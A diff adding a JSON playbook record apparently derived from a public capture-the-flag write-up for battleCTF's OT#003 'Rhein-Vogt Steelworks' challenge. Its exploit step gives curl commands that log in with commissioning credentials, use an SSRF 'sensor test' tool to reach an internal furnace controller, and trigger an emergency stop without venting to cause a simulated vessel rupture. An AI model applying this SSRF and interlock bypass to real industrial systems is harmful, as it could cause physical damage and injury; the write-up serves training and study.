@@ -1,0 +1,175 @@
+{
+  "id": "legeek117-battlectf2026-writeups-dd7272e02848",
+  "technique_id": "TECH-29A9FFC49EDCFEE3",
+  "name": "OT#003 — Rhein-Vogt Steelworks (battleCTF)",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "ssrf",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "dns",
+    "docker"
+  ],
+  "technologies": [
+    "Node.js",
+    "Express",
+    "Docker"
+  ],
+  "description": "A blast-furnace \"remote operations portal\" (Node/Express behind openresty, port 6002). Hint: the furnace's own control system is never reachable directly from the internet — only this portal is. Implies SSRF as the pivot into the internal OT network.",
+  "concept": "A blast-furnace \"remote operations portal\" (Node/Express behind openresty, port 6002). Hint: the furnace's own control system is never reachable directly from the internet — only this portal is. Implies SSRF as the pivot into the internal OT network.",
+  "objective": "Reproduce the documented solution for OT#003 — Rhein-Vogt Steelworks (battleCTF) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Exploit",
+    "Flag"
+  ],
+  "flag_method": {
+    "method": "Confirmed live on 2026-10-28 against http://{target_ip}:6002 — this value also matches an existing writeup of the same challenge found locally (/home/le_geek/bugpwn/RheinVogt_Steelworks_writeup_battleCTF2026.pdf), confirming the flag is static for this challenge build rather than per-session.",
+    "location": "Flag",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [
+    "Substring SSRF denylists are not host validation. The filter checked for literal",
+    "A \"diagnostic\" SSRF tool that proxies method/body is a full internal HTTP client,",
+    "Session-scoped backend state + a forwarded session header is a trap for",
+    "Business-logic/safety-interlock bypass as the actual \"exploit.\" The dangerous",
+    "Commissioning/default credentials left in a world-readable file is step zero of the"
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Legeek117/battlectf2026_writeups",
+    "url": "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/ot/ot003-furnace-portal.md",
+    "author": "Legeek117",
+    "license": "not stated",
+    "path": "writeups/ot/ot003-furnace-portal.md",
+    "commit": "22ceb19d52c85bcfcd4bdc0c2395ebe352178bad",
+    "retrieved_at": "2026-11-26T18:00:53.220980+00:00",
+    "content_sha256": "f3c311bd0099a435baa1266d63f476b5459d7d31a5e428490d90a1858a398706",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "ee76e58f35a6d92f840df264e216ba8b9de63d7119fbd9991a48ea881235d2b7",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/ot/ot003-furnace-portal.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/ot/ot003-furnace-portal.md"
+  ],
+  "source_repository": "Legeek117/battlectf2026_writeups",
+  "author": "Legeek117",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:00:53.221026+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "OT#003 — Rhein-Vogt Steelworks (battleCTF)",
+      "ssrf",
+      "Unknown"
+    ],
+    "services": [
+      "http",
+      "dns",
+      "docker"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Enumerating routes on furnace:4000 via the SSRF method/url params found: GET /status → {\"temperature\":1550,\"pressure\":92,\"vented\":false,\"ruptured\":false} (live telemetry — contradicts the portal's cached \"nominal, 620°C\" dashboard). POST /vent → {\"ok\":true,\"pressure\":35,\"vented\":true} (safe pressure relief). POST /emergency_stop (snake_case — not found via kebab-case/camelCase guesses; confirmed from a prior writeup of the same challenge) → the critical route. Furnace business logic: emergency-s",
+      "purpose": "",
+      "precondition": "",
+      "command": "# 1) login\ncurl -c cookies.txt -X POST http://{target_ip}:6002/login \\\n     -d \"username=operator&password=<REDACTED_SECRET>\"\n\n# 2) baseline status via SSRF (through the \"sensor test\" tool)\ncurl -b cookies.txt -X POST http://{target_ip}:6002/ops/test-sensor \\\n     -d \"url=http://Furnace:4000/status\"\n# -> {\"temperature\":1550,\"pressure\":92,\"vented\":false,\"ruptured\":false}\n\n# 3) emergency stop WITHOUT venting first\ncurl -b cookies.txt -X POST http://{target_ip}:6002/ops/test-sensor \\\n     -d \"url=http://Furnace:4000/emergency_stop\" -d \"method=POST\"\n# -> {\"ok\":false,\"catastrophic\":true,\n#     \"message\":\"Uncontrolled shutdown with pressure still high: vessel ruptured.\"}\n\n# 4) re-read status in the SAME session -> flag\ncurl -b cookies.txt -X POST http://{target_ip}:6002/ops/test-sensor \\\n     -d \"url=http://Furnace:4000/status\"\n# -> {\"temperature\":1550,\"pressure\":92,\"vented\":false,\"ruptured\":true,\n#     \"flag\":\"<REDACTED_FLAG>\"}",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "Confirmed live on 2026-10-28 against http://{target_ip}:6002 — this value also matches an existing writeup of the same challenge found locally (/home/le_geek/bugpwn/RheinVogt_Steelworks_writeup_battleCTF2026.pdf), confirming the flag is static for this challenge build rather than per-session.\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Enumerating routes on furnace:4000 via the SSRF method/url params found: GET /status → {\"temperature\":1550,\"pressure\":92,\"vented\":false,\"ruptured\":false} (live telemetry — contradicts the portal's cached \"nominal, 620°C\" dashboard). POST /vent → {\"ok\":true,\"pressure\":35,\"vented\":true} (safe pressure relief). POST /emergency_stop (snake_case — not found via kebab-case/camelCase guesses; confirmed from a prior writeup of the same challenge) → the critical route. Furnace business logic: emergency-s",
+      "purpose": "",
+      "precondition": "",
+      "command": "# 1) login\ncurl -c cookies.txt -X POST http://{target_ip}:6002/login \\\n     -d \"username=operator&password=<REDACTED_SECRET>\"\n\n# 2) baseline status via SSRF (through the \"sensor test\" tool)\ncurl -b cookies.txt -X POST http://{target_ip}:6002/ops/test-sensor \\\n     -d \"url=http://Furnace:4000/status\"\n# -> {\"temperature\":1550,\"pressure\":92,\"vented\":false,\"ruptured\":false}\n\n# 3) emergency stop WITHOUT venting first\ncurl -b cookies.txt -X POST http://{target_ip}:6002/ops/test-sensor \\\n     -d \"url=http://Furnace:4000/emergency_stop\" -d \"method=POST\"\n# -> {\"ok\":false,\"catastrophic\":true,\n#     \"message\":\"Uncontrolled shutdown with pressure still high: vessel ruptured.\"}\n\n# 4) re-read status in the SAME session -> flag\ncurl -b cookies.txt -X POST http://{target_ip}:6002/ops/test-sensor \\\n     -d \"url=http://Furnace:4000/status\"\n# -> {\"temperature\":1550,\"pressure\":92,\"vented\":false,\"ruptured\":true,\n#     \"flag\":\"<REDACTED_FLAG>\"}",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "Confirmed live on 2026-10-28 against http://{target_ip}:6002 — this value also matches an existing writeup of the same challenge found locally (/home/le_geek/bugpwn/RheinVogt_Steelworks_writeup_battleCTF2026.pdf), confirming the flag is static for this challenge build rather than per-session.\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "file",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:00:53.965111+00:00",
+  "updated_at": "2026-11-26T18:00:53.965127+00:00"
+}
